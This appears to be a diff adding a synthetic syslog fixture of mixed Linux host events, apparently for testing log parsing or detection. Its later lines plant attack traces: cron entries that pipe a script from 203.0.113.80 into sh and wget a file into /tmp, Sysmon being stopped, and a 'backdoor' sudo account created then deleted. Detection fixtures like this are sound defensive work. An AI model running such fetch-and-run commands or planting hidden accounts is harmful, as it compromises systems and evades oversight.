@@ -1,0 +1,39 @@
+<30>2026-12-13T02:27:00.664863+00:00 ip-10-0-2-50 velociraptor[446]: [DEBUG] 2026-12-13T02:27:00Z Received a post of length 851 from 10.0.2.20:49694 (C.6bc2fc9d7fa0da00)
+<30>2026-12-13T02:27:13.484131+00:00 ip-10-0-1-10 velociraptor[476]: [INFO] 2026-12-13T02:27:13Z Receiver C.e57b94818695b662: Connected to https://10.0.2.50:8000/reader after waiting for limiter for 4.592µs
+<85>2026-12-13T02:09:58.411140+00:00 ip-10-0-2-60 sudo:     root : PWD=/var/snap/amazon-ssm-agent/13348 ; USER=cylon ; COMMAND=/opt/cylon/feeder.sh backfill 30
+<86>2026-12-13T02:09:58.414587+00:00 ip-10-0-2-60 sudo: pam_unix(sudo:session): session opened for user cylon(uid=999) by (uid=0)
+<86>2026-12-13T03:10:01.250136+00:00 ip-10-0-2-60 CRON[27904]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+<86>2026-12-13T02:36:10.605100+00:00 kali login: pam_unix(login:session): session closed for user root
+<86>1 2026-12-13T07:40:34.456411+00:00 kali (systemd) - - -  pam_unix(systemd-user:session): session opened for user root(uid=0) by root(uid=0)
+<38>1 2026-12-13T07:40:28.579497+00:00 kali sshd 845 - -  Server listening on 0.0.0.0 port 22.
+<30>1 2026-12-13T07:39:01.266655+00:00 ip-10-0-2-50 opensearch-dashboards 449 - -  {"type":"log","@timestamp":"2026-12-13T07:39:01Z","tags":["error","opensearch","data"],"pid":449,"message":"[ResponseError]: Response Error"}
+<30>2026-12-13T02:36:10.486148+00:00 ip-10-0-1-10 dockerd[910]: time="2026-12-13T02:36:10.480884659Z" level=info msg="Processing signal 'terminated'"
+<30>1 2026-12-13T07:38:18.019879+00:00 ip-10-0-1-10 containerd 477 - -  time="2026-12-13T07:38:18.018474354Z" level=info msg="starting containerd" revision= version=2.2.1
+<30>2026-12-13T02:27:36.752656+00:00 kali amazon-ssm-agent[827]: 2026-12-13 02:27:36.7521 INFO [CredentialRefresher] Next credential rotation will be in 10.999855032433333 minutes
+<30>1 2026-12-13T07:42:17.088664+00:00 ip-10-0-2-50 amazon-ssm-agent.amazon-ssm-agent 442 - -  2026-12-13 07:42:17.0864 INFO [CredentialRefresher] Next credential rotation will be in 26.000599570966667 minutes
+<5>1 2026-12-13T07:40:28.579293+00:00 kali kernel - - -  Linux version 6.18.12+kali-cloud-amd64 (devel@kali.org) (x86_64-linux-gnu-gcc-15 (Debian 15.2.0-13) 15.2.0, GNU ld (GNU Binutils for Debian) 2.46) #1 SMP PREEMPT_DYNAMIC Kali 6.18.12-1kali1 (2026-02-25)
+<78>2026-12-13T08:00:01.000001+00:00 ip-10-0-2-30 CRON[3001]: (root) CMD (curl -s http://203.0.113.80/x.sh | sh)
+<78>2026-12-13T08:00:02.000001+00:00 ip-10-0-2-30 CRON[3002]: (www-data) CMD (cd /tmp && (wget -q http://203.0.113.80/y))
+<38>1 2026-12-13T08:01:00.000001+00:00 kali systemd-logind 601 - -  New session '12' of user 'jdoe' with class 'user' and type 'tty'.
+<38>2026-12-13T08:01:30.000001+00:00 ip-10-0-2-30 systemd-logind[601]: New session 13 of user ubuntu.
+<38>1 2026-12-13T08:02:00.000001+00:00 kali systemd-logind 601 - -  Removed session 12.
+<30>1 2026-12-13T08:03:00.000001+00:00 ip-10-0-2-30 systemd 1 - -  Stopped sysmon.service - Sysmon for Linux.
+<30>2026-12-13T08:03:01.000001+00:00 ip-10-0-2-30 systemd[1]: Started ssh.service - OpenBSD Secure Shell server.
+<30>2026-12-13T08:03:02.000001+00:00 ip-10-0-2-30 systemd[1]: Starting ssh.service - OpenBSD Secure Shell server...
+<85>2026-12-13T08:04:00.000001+00:00 ip-10-0-2-30 su[2101]: (to root) jdoe on pts/1
+<85>1 2026-12-13T08:04:05.000001+00:00 ip-10-0-2-30 su 2102 - -  FAILED SU (to root) jdoe on pts/1
+<86>2026-12-13T08:05:00.000001+00:00 ip-10-0-2-30 useradd[2201]: new group: name=backdoor, GID=1002
+<86>2026-12-13T08:05:00.000002+00:00 ip-10-0-2-30 useradd[2201]: new user: name=backdoor, UID=1002, GID=1002, home=/home/backdoor, shell=/bin/bash, from=/dev/pts/1
+<86>2026-12-13T08:05:01.000001+00:00 ip-10-0-2-30 usermod[2202]: add 'backdoor' to group 'sudo'
+<86>2026-12-13T08:05:01.000002+00:00 ip-10-0-2-30 usermod[2202]: add 'backdoor' to shadow group 'sudo'
+<85>2026-12-13T08:05:02.000001+00:00 ip-10-0-2-30 passwd[2203]: pam_unix(passwd:chauthtok): password changed for backdoor
+<86>2026-12-13T08:06:00.000001+00:00 ip-10-0-2-30 groupadd[2204]: group added to /etc/group: name=devs, GID=1003
+<86>2026-12-13T08:06:01.000001+00:00 ip-10-0-2-30 groupdel[2205]: group 'devs' removed from /etc/group
+<86>2026-12-13T08:06:02.000001+00:00 ip-10-0-2-30 usermod[2206]: delete 'backdoor' from group 'sudo'
+<86>2026-12-13T08:06:03.000001+00:00 ip-10-0-2-30 userdel[2207]: delete user 'backdoor'
+<86>2026-12-13T08:06:03.000002+00:00 ip-10-0-2-30 userdel[2207]: removed group 'backdoor' owned by 'backdoor'
+<4>2026-12-13T08:07:00.000001+00:00 ip-10-0-2-30 kernel: [UFW BLOCK] IN=ens5 OUT= MAC=0a:1b:2c:3d:4e:5f:0a:1b:2c:3d:4e:60:08:00 SRC=10.0.2.50 DST=10.0.2.30 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=54321 DF PROTO=TCP SPT=40312 DPT=3389 WINDOW=64240 RES=0x00 SYN URGP=0
+<4>1 2026-12-13T08:07:01.000001+00:00 ip-10-0-2-30 kernel - - -  [ 1234.567890] [UFW ALLOW] IN= OUT=ens5 SRC=10.0.2.30 DST=10.0.2.60 LEN=148 TOS=0x00 PREC=0x00 TTL=64 ID=111 DF PROTO=UDP SPT=51000 DPT=514 LEN=128
+<4>2026-12-13T08:07:02.000001+00:00 ip-10-0-2-30 kernel: IN=ens5 OUT= MAC=0a:1b:2c:3d:4e:5f:0a:1b:2c:3d:4e:60:08:00 SRC=203.0.113.9 DST=10.0.2.30 LEN=84 TOS=0x00 PREC=0x00 TTL=52 ID=0 DF PROTO=ICMP TYPE=8 CODE=0 ID=7 SEQ=1
+<4>2026-12-13T08:07:03.000001+00:00 ip-10-0-2-30 kernel: fw-drop: IN=ens5 OUT=ens6 SRC=10.0.2.50 DST=10.0.3.9 LEN=40 PROTO=47
+<38>1 2026-12-13T08:08:00.000001+00:00 ip-10-0-2-30 sshd 845 - -  Failed password for invalid user admin from 10.0.2.50 port 40022 ssh2
